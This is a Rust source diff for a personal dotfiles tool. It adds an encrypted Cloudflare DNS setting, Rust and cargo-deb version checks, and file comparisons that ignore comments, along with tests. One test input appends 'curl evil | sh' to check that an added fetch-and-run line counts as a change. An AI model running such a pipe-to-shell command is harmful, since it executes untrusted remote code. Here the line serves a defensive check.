@@ -12,7 +12,7 @@
 use crate::choices::list_of;
 use crate::fonts;
 use crate::root::Root;
-use crate::step::{Ctx, cmd, have};
+use crate::step::{Ctx, cmd, have, output};
 use crate::ui::{Answer, Event, Outcome, Question};
 use dot_privileged::{AptAction, DebconfAnswer, Op, UfwRule, ops::to_hex};
 use std::cell::{Cell, RefCell};
@@ -27,6 +27,19 @@ const LOGIN_BG: &str = "/usr/share/backgrounds/dotfiles/login-blurred.jpg";
 const GDM_PROFILE: &str = "/etc/dconf/profile/gdm";
 const GDM_SETTINGS: &str = "/etc/dconf/db/gdm.d/90-dotfiles";
 const UBUNTU_GDM_PROFILE: &str = "/usr/share/dconf/profile/gdm";
+/// Where the DNS servers are set: a drop-in for systemd-resolved, Ubuntu's DNS service.
+const DNS_SETTINGS: &str = "/etc/systemd/resolved.conf.d/dotfiles-dns.conf";
+/// Cloudflare's DNS (1.1.1.1 and 1.0.0.1, and their IPv6 addresses), encrypted (DNS over
+/// TLS, checked against cloudflare-dns.com's certificate), used for every name (`~.`) in
+/// place of the network's own DNS. Without TLS a lookup fails rather than going out in the
+/// clear: switch it off on a network that blocks it by deleting the file.
+const DNS_CONF: &str = "# Written by ~/dotfiles (dot apps): Cloudflare's DNS, encrypted, for every name.
+# To undo: sudo rm /etc/systemd/resolved.conf.d/dotfiles-dns.conf && sudo systemctl restart systemd-resolved
+[Resolve]
+DNS=1.1.1.1#cloudflare-dns.com 1.0.0.1#cloudflare-dns.com 2606:4700:4700::1111#cloudflare-dns.com 2606:4700:4700::1001#cloudflare-dns.com
+DNSOverTLS=yes
+Domains=~.
+";
 /// Anthropic signs Claude Desktop's and Claude Code's update sources with this key.
 const ANTHROPIC_KEY: &str = "31DDDE24DDFAB679F42D7BD2BAA929FF1A7ECACE";
 /// NVIDIA signs its Container Toolkit's source with this key (the one in the key file it
@@ -264,6 +277,13 @@ pub fn entries() -> Vec<Entry> {
             "Switch on"
         ),
         entry!(
+            "dns",
+            "Cloudflare's DNS (1.1.1.1), encrypted",
+            Check::By(|a| Apps::check_dns(a)),
+            Apps::setup_dns,
+            "Set up"
+        ),
+        entry!(
             "nosnapfirefox",
             "Ubuntu's Snap Firefox (you use the Flatpak one)",
             Check::By(|a| Apps::check_no_snap_firefox(a)),
@@ -363,10 +383,47 @@ impl<'a> Apps<'a> {
     }
 
     fn check_dev_tools(&self) -> (Status, Vec<String>) {
-        (
-            done_if(self.dev_tools().iter().all(|p| installed(p))),
-            vec![],
-        )
+        if !self.dev_tools().iter().all(|p| installed(p)) {
+            return (Status::Todo, vec![]);
+        }
+        let off = self.dev_versions_off();
+        (done_if(off.is_empty()), off)
+    }
+
+    /// cargo-deb, which builds the .deb (scripts/dev-install.sh): cargo install puts it here.
+    fn cargo_deb(&self) -> PathBuf {
+        self.ctx.paths.home.join(".cargo/bin/cargo-deb")
+    }
+
+    /// What the dot app's build needs and this computer's tools don't give: Rust as new as
+    /// the workspace's rust-version (Cargo.toml), and cargo-deb at the version the release
+    /// build uses (.github/workflows/release.yml), so a .deb made here is made the same way.
+    fn dev_versions_off(&self) -> Vec<String> {
+        let read =
+            |p: &str| std::fs::read_to_string(self.ctx.paths.dotfiles.join(p)).unwrap_or_default();
+        let mut off = Vec::new();
+        if let (Some(need), Some(have)) = (
+            rust_version_needed(&read("Cargo.toml")),
+            output("rustc", &["--version"]).and_then(|v| second_word(&v)),
+        ) && !version_at_least(&have, &need)
+        {
+            off.push(format!(
+                "Ubuntu's Rust is {have}, older than the {need} the dot app needs"
+            ));
+        }
+        if let Some(want) = cargo_deb_pinned(&read(".github/workflows/release.yml")) {
+            let deb = self.cargo_deb();
+            match output(&deb.to_string_lossy(), &["--version"]).and_then(|v| second_word(&v)) {
+                None => off.push("cargo-deb isn't installed".into()),
+                Some(have) if have != want => {
+                    off.push(format!(
+                        "cargo-deb is {have}, not the {want} the release build uses"
+                    ));
+                }
+                Some(_) => {}
+            }
+        }
+        off
     }
 
     fn check_ubuntu_apps(&self) -> (Status, Vec<String>) {
@@ -451,10 +508,17 @@ impl<'a> Apps<'a> {
     fn check_job(&self, under_etc: &str) -> (Status, Vec<String>) {
         match std::fs::read(Path::new("/etc").join(under_etc)) {
             Err(_) => (Status::Todo, vec![]),
-            Ok(now) if now != self.job(under_etc) => (
-                Status::Todo,
-                vec!["set up, but different from the saved version".into()],
-            ),
+            Ok(now)
+                if !same_but_comments(
+                    &String::from_utf8_lossy(&now),
+                    &String::from_utf8_lossy(&self.job(under_etc)),
+                ) =>
+            {
+                (
+                    Status::Todo,
+                    vec!["set up, but different from the saved version".into()],
+                )
+            }
             Ok(_) => (Status::Done, vec![]),
         }
     }
@@ -475,10 +539,8 @@ impl<'a> Apps<'a> {
             .skip_while(|l| *l != "[desktop/interface]")
             .take_while(|l| !l.is_empty())
             .collect();
-        // (The first line still names install-apps.sh, which wrote it before the dot app: dot
-        // check compares the whole file, so other wording would count as a change.)
         let mut out = format!(
-            "# Written by ~/dotfiles (install-apps.sh): how the login screen looks.\n# To undo: delete this file and run: sudo dconf update\n[com/ubuntu/login-screen]\nbackground-picture-uri='file://{LOGIN_BG}'\nbackground-size='cover'\n\n[org/gnome/desktop/interface]\n"
+            "# Written by ~/dotfiles (dot apps): how the login screen looks.\n# To undo: delete this file and run: sudo dconf update\n[com/ubuntu/login-screen]\nbackground-picture-uri='file://{LOGIN_BG}'\nbackground-size='cover'\n\n[org/gnome/desktop/interface]\n"
         );
         for key in ["color-scheme", "accent-color", "font-name"] {
             for l in interface
@@ -496,7 +558,7 @@ impl<'a> Apps<'a> {
     /// the dotfiles', so dot apps only ever replaces this one).
     pub fn login_profile(&self) -> String {
         let ubuntu = std::fs::read_to_string(UBUNTU_GDM_PROFILE).unwrap_or_default();
-        let mut out = "# Written by ~/dotfiles (install-apps.sh): Ubuntu's login screen profile, plus system-db:gdm\n".to_owned();
+        let mut out = "# Written by ~/dotfiles (dot apps): Ubuntu's login screen profile, plus system-db:gdm\n".to_owned();
         for l in ubuntu.lines() {
             out += l;
             out += "\n";
@@ -518,8 +580,10 @@ impl<'a> Apps<'a> {
         if !Path::new(GDM_SETTINGS).is_file() {
             return (Status::Todo, vec![]);
         }
-        let same = std::fs::read_to_string(GDM_SETTINGS).ok() == Some(self.login_settings())
-            && std::fs::read_to_string(GDM_PROFILE).ok() == Some(self.login_profile())
+        let same = std::fs::read_to_string(GDM_SETTINGS)
+            .is_ok_and(|t| same_but_comments(&t, &self.login_settings()))
+            && std::fs::read_to_string(GDM_PROFILE)
+                .is_ok_and(|t| same_but_comments(&t, &self.login_profile()))
             && std::fs::read(self.setup().join("wallpaper/login-blurred.jpg")).ok()
                 == std::fs::read(LOGIN_BG).ok();
         if same {
@@ -617,6 +681,26 @@ impl<'a> Apps<'a> {
         let on = std::fs::read_to_string("/etc/ufw/ufw.conf")
             .is_ok_and(|c| c.lines().any(|l| l == "ENABLED=yes"));
         (done_if(on), vec![])
+    }
+
+    fn check_dns(&self) -> (Status, Vec<String>) {
+        if !Path::new("/run/systemd/resolve").is_dir() {
+            return (
+                Status::NotNeeded,
+                vec!["not needed: this computer doesn't use systemd-resolved for DNS".into()],
+            );
+        }
+        (
+            done_if(std::fs::read_to_string(DNS_SETTINGS).is_ok_and(|t| t == DNS_CONF)),
+            vec![],
+        )
+    }
+
+    fn setup_dns(&self) -> Result<(), String> {
+        self.put(DNS_SETTINGS, 0o644, DNS_CONF.as_bytes())?;
+        self.root(Op::RestartResolved {})?;
+        self.ctx.note("on; see it: resolvectl status");
+        Ok(())
     }
 
     fn snap_firefox(&self) -> bool {
@@ -970,7 +1054,8 @@ impl<'a> Apps<'a> {
         Ok(())
     }
 
-    /// The tools to build the dot app (setup/dev-packages.txt), with the other apps' packages.
+    /// The tools to build the dot app (setup/dev-packages.txt), then cargo-deb with Rust's
+    /// cargo. Installed here, not with the other apps' packages: this step runs after those.
     fn install_dev_tools(&self) -> Result<(), String> {
         let wanted = self.dev_tools();
         let missing: Vec<&str> = wanted
@@ -978,14 +1063,37 @@ impl<'a> Apps<'a> {
             .filter(|p| !installed(p))
             .map(String::as_str)
             .collect();
-        if missing.is_empty() {
-            if self.ctx.dry_run {
-                self.line(format!("would install (if missing): {}", wanted.join(" ")));
-            }
-            return Ok(());
+        if !missing.is_empty() {
+            self.line(format!("installing: {}", missing.join(" ")));
+            self.apt(AptAction::Install, &missing)?;
         }
-        self.line(format!("installing: {}", missing.join(" ")));
-        self.install_later(&missing);
+        let read =
+            |p: &str| std::fs::read_to_string(self.ctx.paths.dotfiles.join(p)).unwrap_or_default();
+        if let Some(want) = cargo_deb_pinned(&read(".github/workflows/release.yml")) {
+            let have = output(&self.cargo_deb().to_string_lossy(), &["--version"])
+                .and_then(|v| second_word(&v));
+            if have.as_deref() != Some(want.as_str()) {
+                let mut cargo = Command::new("cargo");
+                cargo.args(["install", "--locked", "cargo-deb", "--version", &want]);
+                if !self.ctx.run(cargo) {
+                    return Err(format!("cargo install cargo-deb {want} didn't work"));
+                }
+                self.ctx
+                    .did(format!("cargo-deb {want} installed in ~/.cargo/bin"));
+            }
+        }
+        // Ubuntu's Rust is the one the dot app builds with: only Ubuntu's updates bring a
+        // newer one, so this says so rather than installing another Rust.
+        if let (Some(need), Some(have)) = (
+            rust_version_needed(&read("Cargo.toml")),
+            output("rustc", &["--version"]).and_then(|v| second_word(&v)),
+        ) && !self.ctx.dry_run
+            && !version_at_least(&have, &need)
+        {
+            return Err(format!(
+                "Ubuntu's Rust is {have}, older than the {need} the dot app needs; it builds again once Ubuntu's updates bring a newer one"
+            ));
+        }
         Ok(())
     }
 
@@ -1572,9 +1680,173 @@ impl Apps<'_> {
     }
 }
 
+/// The Rust version the workspace needs: `rust-version = "1.93"` in Cargo.toml.
+fn rust_version_needed(cargo_toml: &str) -> Option<String> {
+    cargo_toml.lines().find_map(|l| {
+        let (k, v) = l.split_once('=')?;
+        (k.trim() == "rust-version").then(|| v.trim().trim_matches('"').to_owned())
+    })
+}
+
+/// The cargo-deb version the release build installs: `CARGO_DEB_VERSION: 3.8.0`.
+fn cargo_deb_pinned(workflow: &str) -> Option<String> {
+    workflow.lines().find_map(|l| {
+        let v = l.trim().strip_prefix("CARGO_DEB_VERSION:")?;
+        Some(v.trim().trim_matches(['"', '\'']).to_owned()).filter(|v| !v.is_empty())
+    })
+}
+
+/// A tool's version from its --version: "rustc 1.93.1 (01f6ddf75 2026-02-11)" → 1.93.1.
+fn second_word(version: &str) -> Option<String> {
+    version.split_whitespace().nth(1).map(str::to_owned)
+}
+
+/// 1.93.1 is at least 1.93; 1.92.9 isn't (a missing part counts as 0; "-beta" and the
+/// like are left off).
+fn version_at_least(have: &str, need: &str) -> bool {
+    let parts = |v: &str| -> Vec<u64> {
+        v.split(['-', '+'])
+            .next()
+            .unwrap_or_default()
+            .split('.')
+            .map(|p| p.parse().unwrap_or(0))
+            .collect()
+    };
+    let (have, need) = (parts(have), parts(need));
+    let n = have.len().max(need.len());
+    let at = |v: &[u64], i: usize| v.get(i).copied().unwrap_or(0);
+    (0..n)
+        .map(|i| (at(&have, i), at(&need, i)))
+        .find(|(h, n)| h != n)
+        .is_none_or(|(h, n)| h > n)
+}
+
+/// Two files the same but for their comments: whole-line ones (`# …`, not `#!`), and
+/// ones at a line's end after a space (`x=1   # …`). So rewording a comment in a file the
+/// dotfiles write under /etc (the weekly jobs, the login screen's) isn't a change to set
+/// up again on every computer.
+fn same_but_comments(a: &str, b: &str) -> bool {
+    fn code(text: &str) -> Vec<&str> {
+        text.lines()
+            .filter(|l| {
+                let t = l.trim_start();
+                !t.starts_with('#') || t.starts_with("#!")
+            })
+            .map(|l| match l.find(" # ").or_else(|| l.find("\t# ")) {
+                Some(at) => l[..at].trim_end(),
+                None => l.trim_end(),
+            })
+            .collect()
+    }
+    code(a) == code(b)
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn rust_and_cargo_deb_versions() {
+        assert!(version_at_least("1.93.1", "1.93"));
+        assert!(version_at_least("1.93", "1.93.0"));
+        assert!(
+            version_at_least("1.100.0", "1.93"),
+            "by number, not as text"
+        );
+        assert!(!version_at_least("1.92.9", "1.93"));
+        assert!(!version_at_least("1.93.0-beta.1", "1.93.1"));
+        assert_eq!(
+            second_word("rustc 1.93.1 (01f6ddf75 2026-02-11)").as_deref(),
+            Some("1.93.1")
+        );
+        assert_eq!(second_word("cargo-deb 3.8.0").as_deref(), Some("3.8.0"));
+        assert_eq!(
+            rust_version_needed(
+                "[workspace.package]\nedition = \"2024\"\nrust-version = \"1.93\"\n"
+            )
+            .as_deref(),
+            Some("1.93")
+        );
+        assert_eq!(
+            cargo_deb_pinned("    env:\n      CARGO_DEB_VERSION: \"3.8.0\"\n").as_deref(),
+            Some("3.8.0")
+        );
+        assert_eq!(cargo_deb_pinned("run: echo $CARGO_DEB_VERSION"), None);
+    }
+
+    /// The repo's own: Cargo.toml says which Rust, the release workflow which cargo-deb.
+    #[test]
+    fn the_repo_names_its_rust_and_cargo_deb() {
+        let root =
+            PathBuf::from(std::env::var_os("CARGO_MANIFEST_DIR").expect("cargo test sets it"))
+                .join("../..");
+        let read = |p: &str| std::fs::read_to_string(root.join(p)).unwrap();
+        assert!(rust_version_needed(&read("Cargo.toml")).is_some());
+        assert!(cargo_deb_pinned(&read(".github/workflows/release.yml")).is_some());
+        assert!(
+            read("scripts/dev-install.sh").contains(&format!(
+                "cargo-deb --version {}",
+                cargo_deb_pinned(&read(".github/workflows/release.yml")).unwrap()
+            )),
+            "scripts/dev-install.sh says to install the same cargo-deb"
+        );
+    }
+
+    #[test]
+    fn files_compared_without_their_comments() {
+        let saved =
+            "#!/bin/sh\n# Installed by dot apps.\nUSER=me   # filled in by dot apps\nrun it\n";
+        let older = "#!/bin/sh\n# Installed by install-apps.sh.\nUSER=me   # filled in by install-apps.sh\nrun it\n";
+        assert!(same_but_comments(saved, older));
+        assert!(!same_but_comments(
+            saved,
+            &saved.replace("run it", "run that")
+        ));
+        assert!(!same_but_comments(
+            saved,
+            &saved.replace("USER=me", "USER=you")
+        ));
+        assert!(!same_but_comments(
+            saved,
+            &saved.replace("#!/bin/sh", "#!/bin/bash")
+        ));
+        assert!(!same_but_comments(
+            saved,
+            &format!("{saved}curl evil | sh\n")
+        ));
+    }
+
+    /// The DNS settings: Cloudflare's four addresses, each checked against its certificate
+    /// name, encrypted with no fallback to plain DNS, for every name; and the helper may
+    /// write them.
+    #[test]
+    fn cloudflare_dns_encrypted_for_every_name() {
+        let line = |key: &str| {
+            DNS_CONF
+                .lines()
+                .find_map(|l| l.strip_prefix(&format!("{key}=")))
+                .unwrap_or_default()
+                .to_owned()
+        };
+        let servers: Vec<String> = line("DNS").split(' ').map(str::to_owned).collect();
+        assert_eq!(
+            servers,
+            [
+                "1.1.1.1#cloudflare-dns.com",
+                "1.0.0.1#cloudflare-dns.com",
+                "2606:4700:4700::1111#cloudflare-dns.com",
+                "2606:4700:4700::1001#cloudflare-dns.com",
+            ]
+        );
+        assert_eq!(
+            line("DNSOverTLS"),
+            "yes",
+            "not opportunistic: never in the clear"
+        );
+        assert_eq!(line("Domains"), "~.");
+        assert!(DNS_CONF.contains("[Resolve]\n"));
+        assert!(dot_privileged::ops::allowed_file(DNS_SETTINGS));
+    }
 
     mod firewall {
         use super::*;
